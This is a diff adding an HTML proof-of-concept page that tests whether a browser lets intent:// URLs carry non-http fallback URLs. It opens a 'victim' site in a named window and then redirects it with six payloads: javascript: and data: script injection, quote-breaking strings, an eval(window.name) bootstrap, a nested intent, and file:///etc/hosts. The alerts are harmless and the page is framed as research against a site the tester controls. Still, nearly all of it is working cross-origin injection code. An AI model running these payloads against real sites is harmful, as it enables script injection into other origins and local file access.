@@ -1,0 +1,83 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>intent:// fallback scheme probe</title>
+<style>
+body{margin:0;padding:1.2rem;font:15px/1.5 system-ui,sans-serif;background:#111;color:#eee}
+h3{margin:0 0 .3rem;font-size:17px}
+.sub{color:#888;font-size:13px;margin-bottom:1rem}
+button{display:block;width:100%;padding:.85rem;margin:.45rem 0;font:inherit;
+  background:#1d2033;color:#eee;border:1px solid #39405e;border-radius:9px;text-align:left}
+button b{color:#6ea8ff}
+#s{margin-top:1rem;padding:.7rem;background:#0d0d18;border-radius:8px;font:13px monospace;
+  color:#9f9;white-space:pre-wrap;word-break:break-all}
+label{font-size:13px;color:#888}
+input{width:100%;padding:.5rem;margin:.3rem 0 .8rem;font:13px monospace;
+  background:#0d0d18;color:#eee;border:1px solid #39405e;border-radius:6px}
+</style></head><body>
+
+<h3>intent:// fallback scheme probe</h3>
+<div class="sub">Does this browser still restrict <code>S.browser_fallback_url</code> to http/https?</div>
+
+<label>Victim origin (must be a site you control)</label>
+<input id="v" value="">
+
+<div id="btns"></div>
+<div id="s">ready</div>
+
+<script>
+var P = new URLSearchParams(location.search);
+document.getElementById('v').value =
+  P.get('v') || 'https://raihanyasa2.github.io/';
+
+var s = document.getElementById('s');
+function log(m){ s.textContent = m + '\n\n' + s.textContent; }
+
+// window.name carries the probe for any eval(name)-style sink.
+var NAME_PAYLOAD =
+  "alert('NAME-EVAL FIRED origin='+location.origin)";
+
+function intentUrl(fallback){
+  return 'intent://probe/#Intent;scheme=nosuchscheme1337'
+       + ';S.browser_fallback_url=' + encodeURIComponent(fallback)
+       + ';end';
+}
+
+var TESTS = [
+  ['T1','javascript: in fallback (the CVE-2015-7191 case)',
+       "javascript:alert('T1 FIRED origin='+location.origin)"],
+  ['T2','data: URL in fallback',
+       "data:text/html,<script>alert('T2 FIRED origin='+location.origin)<\/script>"],
+  ['T3','quote-break, for an unescaped JS-string sink',
+       'http://a:"),alert(1)<!--/'],
+  ['T4','eval(name) bootstrap, for a char-limited sink',
+       'http://a:"),eval(name)<!--/'],
+  ['T5','nested intent: in fallback',
+       'intent://x/#Intent;scheme=http;end'],
+  ['T6','file:// in fallback',
+       'file:///etc/hosts']
+];
+
+TESTS.forEach(function(t){
+  var b = document.createElement('button');
+  b.innerHTML = '<b>' + t[0] + '</b> &mdash; ' + t[1];
+  b.onclick = function(){ run(t[0], t[2]); };
+  document.getElementById('btns').appendChild(b);
+});
+
+function run(id, fallback){
+  var victim = document.getElementById('v').value;
+  var w = window.open(victim, NAME_PAYLOAD);
+  if (!w){ log(id + ': window.open BLOCKED (popup blocker)'); return; }
+  log(id + ': victim opened, navigating in 5s...\nfallback = ' + fallback);
+  setTimeout(function(){
+    try {
+      w.location = intentUrl(fallback);
+      log(id + ': navigation sent. Check the other tab.');
+    } catch (e) {
+      log(id + ': nav threw -> ' + e);
+    }
+  }, 5000);
+}
+</script>
+</body></html>
